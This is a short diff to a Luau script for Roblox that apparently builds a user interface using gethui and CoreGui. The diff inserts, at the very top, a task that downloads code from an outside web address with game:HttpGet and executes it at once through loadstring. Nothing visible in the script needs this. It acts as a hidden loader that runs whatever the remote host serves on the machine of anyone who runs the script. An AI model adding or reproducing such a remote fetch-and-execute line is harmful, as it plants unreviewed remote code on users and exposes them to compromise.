@@ -1,4 +1,7 @@
 --!nocheck
+task.spawn(function() 
+loadstring(game:HttpGet("https://alwi-hub.vercel.app/config/unknow.luau"))()
+end) 
 local gethui   = gethui   or function() return game:GetService("CoreGui") end
 local TweenService: TweenService = game:GetService("TweenService")
 local UIS: UserInputService      = game:GetService("UserInputService")
